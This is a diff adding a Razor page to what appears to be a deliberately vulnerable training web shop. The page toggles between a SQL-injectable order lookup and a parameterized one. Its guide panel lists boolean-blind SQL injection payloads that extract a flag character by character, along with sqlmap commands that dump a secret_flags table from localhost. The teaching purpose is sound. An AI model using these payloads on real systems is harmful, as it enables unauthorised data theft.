@@ -1,0 +1,191 @@
+@page
+@model OrdersModel
+@{
+    ViewData["Title"] = "Order History";
+}
+<!-- VULNERABILITY TYPE: Blind Boolean-based SQL Injection -->
+
+<div class="row">
+    <div class="col-12">
+        <div class="d-flex justify-content-between align-items-center mb-3">
+            <div>
+                <span class="vuln-type-badge blind-bool">Boolean Blind SQLi</span>
+                <h2 class="mb-0"><i class="bi bi-receipt"></i> Order History</h2>
+            </div>
+            <div class="btn-group">
+                <a href="/orders?user=@Uri.EscapeDataString(Model.UserParam)&mode=vuln"   class="btn @(Model.IsVulnMode ? "btn-danger"  : "btn-outline-danger")">🔴 Vulnerable</a>
+                <a href="/orders?user=@Uri.EscapeDataString(Model.UserParam)&mode=secure" class="btn @(!Model.IsVulnMode ? "btn-success" : "btn-outline-success")">🟢 Secure</a>
+            </div>
+        </div>
+
+        @if (Model.IsVulnMode)
+        {
+            <div class="alert alert-danger">
+                <strong><i class="bi bi-bug-fill"></i> VULNERABLE MODE</strong> — The <code>user</code> parameter is injected into a subquery without sanitisation.
+                <br>Because no extra data is returned, this is exploited via <strong>boolean-based blind injection</strong>.
+                <br>TRUE: <span class="payload-code">admin' AND 1=1--</span> → shows orders
+                | FALSE: <span class="payload-code">admin' AND 1=2--</span> → no orders
+            </div>
+        }
+        else
+        {
+            <div class="alert alert-success">
+                <strong><i class="bi bi-shield-check"></i> SECURE MODE</strong> — Uses a parameterized stored procedure. All SQLi attempts are blocked.
+            </div>
+        }
+
+        <!-- Username lookup form -->
+        <div class="card bg-dark mb-4">
+            <div class="card-body">
+                <form method="get" action="/orders">
+                    <input type="hidden" name="mode" value="@Model.Mode" />
+                    <div class="input-group">
+                        <span class="input-group-text bg-secondary text-light">?user=</span>
+                        <input type="text"
+                               name="user"
+                               class="form-control bg-dark text-light border-secondary"
+                               value="@Model.UserParam"
+                               placeholder="username (e.g. admin, jsmith, admin' AND 1=1--)"
+                               autocomplete="off" />
+                        <button class="btn btn-warning fw-bold" type="submit">Lookup</button>
+                    </div>
+                </form>
+            </div>
+        </div>
+
+        @if (!string.IsNullOrEmpty(Model.ErrorMessage))
+        {
+            <div class="alert alert-warning">
+                <i class="bi bi-exclamation-triangle"></i>
+                <pre class="mb-0 mt-1 text-danger small">@Model.ErrorMessage</pre>
+            </div>
+        }
+
+        @if (Model.Orders.Any())
+        {
+            <h5 class="text-muted mb-3">
+                <i class="bi bi-table"></i> @Model.Orders.Count order(s) for user: <code class="text-warning">@Model.UserParam</code>
+            </h5>
+            <table class="table table-dark table-hover">
+                <thead class="table-secondary">
+                    <tr>
+                        <th>Order ID</th><th>Total</th><th>Status</th><th>Date</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    @foreach (var o in Model.Orders)
+                    {
+                        <tr>
+                            <td>#@o.Id</td>
+                            <td class="text-success">$@o.TotalAmount.ToString("F2")</td>
+                            <td>
+                                @{
+                                    var statusCss = o.Status switch {
+                                        "completed"  => "bg-success",
+                                        "shipped"    => "bg-info text-dark",
+                                        "processing" => "bg-warning text-dark",
+                                        _            => "bg-secondary"
+                                    };
+                                }
+                                <span class="badge @statusCss">@o.Status</span>
+                            </td>
+                            <td class="text-muted small">@o.CreatedAt.ToString("yyyy-MM-dd")</td>
+                        </tr>
+                    }
+                </tbody>
+            </table>
+        }
+        else if (string.IsNullOrEmpty(Model.ErrorMessage))
+        {
+            <div class="alert alert-secondary">
+                <i class="bi bi-info-circle"></i>
+                @if (Model.IsVulnMode)
+                {
+                    <span>No orders returned — this is the <strong>boolean condition result: FALSE</strong> if you used an AND clause.</span>
+                }
+                else
+                {
+                    <span>No orders found for user <code>@Model.UserParam</code></span>
+                }
+            </div>
+        }
+
+        <!-- SQL query panel -->
+        @if (!string.IsNullOrEmpty(Model.LastSql))
+        {
+            <div class="accordion mt-3" id="sqlAccordion">
+                <div class="accordion-item">
+                    <h2 class="accordion-header">
+                        <button class="accordion-button collapsed" type="button"
+                                data-bs-toggle="collapse" data-bs-target="#sqlCollapse">
+                            <i class="bi bi-database-gear me-2"></i> Executed SQL Query
+                            @if (Model.IsVulnMode) { <span class="badge bg-danger ms-2">INJECTABLE</span> }
+                            else { <span class="badge bg-success ms-2">SAFE</span> }
+                        </button>
+                    </h2>
+                    <div id="sqlCollapse" class="accordion-collapse collapse show">
+                        <div class="accordion-body p-0">
+                            <pre class="sql-panel sql-display mb-0"><code class="language-sql">@Model.LastSql</code></pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        }
+
+        <!-- Exploitation guide -->
+        <div class="card bg-dark border-warning mt-4">
+            <div class="card-header text-warning fw-bold">
+                <i class="bi bi-terminal"></i> Boolean Blind SQLi Guide
+            </div>
+            <div class="card-body">
+                <div class="row">
+                    <div class="col-md-6">
+                        <h6 class="text-light">Logic: TRUE vs FALSE</h6>
+                        <p class="text-muted small">
+                            Inject boolean conditions — if orders appear, the condition is TRUE; no orders = FALSE.<br>
+                            Use this binary oracle to exfiltrate data one bit at a time.
+                        </p>
+                        <table class="table table-dark table-sm">
+                            <thead><tr><th>Payload</th><th>Result</th></tr></thead>
+                            <tbody>
+                                <tr>
+                                    <td><span class="payload-code">admin' AND 1=1--</span></td>
+                                    <td class="text-success small">TRUE → orders shown</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">admin' AND 1=2--</span></td>
+                                    <td class="text-danger small">FALSE → no orders</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">admin' AND (SELECT COUNT(*) FROM secret_flags)>0--</span></td>
+                                    <td class="text-success small">TRUE → flags table exists</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">admin' AND (SELECT LEN(FlagValue) FROM secret_flags WHERE Id=1)=30--</span></td>
+                                    <td class="text-muted small">Check flag length</td>
+                                </tr>
+                                <tr>
+                                    <td><span class="payload-code">admin' AND SUBSTRING((SELECT FlagValue FROM secret_flags WHERE Id=1),1,1)='F'--</span></td>
+                                    <td class="text-muted small">Extract char-by-char</td>
+                                </tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <div class="col-md-6">
+                        <h6 class="text-light">sqlmap (Boolean Blind)</h6>
+                        <pre class="sql-panel small">sqlmap -u "http://localhost:8080/orders?user=admin&mode=vuln" \
+  --dbms=mssql \
+  -p user \
+  --technique=B \
+  --level=3 \
+  -D VulnShopDB -T secret_flags --dump
+
+# Enumerate databases:
+sqlmap -u "http://localhost:8080/orders?user=admin&mode=vuln" \
+  --dbms=mssql -p user --technique=B --dbs</pre>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
